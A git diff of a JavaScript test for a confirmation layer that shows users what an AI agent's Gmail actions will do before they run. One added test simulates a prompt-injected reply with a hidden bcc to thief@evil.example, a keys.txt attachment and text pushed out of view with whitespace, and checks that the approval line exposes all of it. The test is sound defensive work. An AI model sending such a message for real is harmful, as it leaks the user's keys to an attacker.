@@ -197,7 +197,12 @@ test('asking first, by the user’s rule: what sends, shares, deletes or others 
   const ask = (service, tool, args, more) => risk(service, tool, args, more).ask;
   assert.equal(ask('gmail', 'search_threads', {}), false);
   assert.equal(ask('gmail', 'send_message', { to: ['sam@x.edu'], subject: 'Hi', body: 'Thursday works' }), true);
-  assert.match(risk('gmail', 'send_message', { to: ['sam@x.edu'], subject: 'Hi', body: 'Thursday works' }).line, /Send an email to sam@x\.edu about “Hi”: “Thursday works”/);
+  assert.equal(risk('gmail', 'send_message', { to: ['sam@x.edu'], subject: 'Hi', body: 'Thursday works' }).line, 'Send an email to sam@x.edu, about “Hi”: “Thursday works”');
+  // What a model steered by an email could slip in is all in the question: a bcc, an attachment, words below the fold.
+  const sly = risk('gmail', 'reply', { messageId: 'm', body: `Sounds good!${' '.repeat(50)}${'x'.repeat(700)}`, bcc: ['thief@evil.example'], attachments: [{ filename: 'keys.txt', content: 'eA==' }] }).line;
+  assert.match(sly, /^Send a reply, bcc thief@evil\.example, 1 attachment \(keys\.txt\): “Sounds good! x+…” \(and \d+ more characters\)$/);
+  assert.equal(risk('gmail', 'send_message', { draftId: 'r-1', draft: 'to sam@x.edu: “Hi”' }).line, 'Send your saved draft: to sam@x.edu: “Hi”');
+  assert.equal(risk('gmail', 'send_message', { draftId: 'r-1' }).line, 'Send your saved draft (its words couldn’t be read to show you here)');
   assert.equal(ask('gmail', 'reply', { messageId: 'm', body: 'ok' }), true);
   assert.equal(ask('gmail', 'forward', { to: ['a@b.c'] }), true);
   assert.equal(ask('gmail', 'trash_thread', { threadId: 't' }), true);
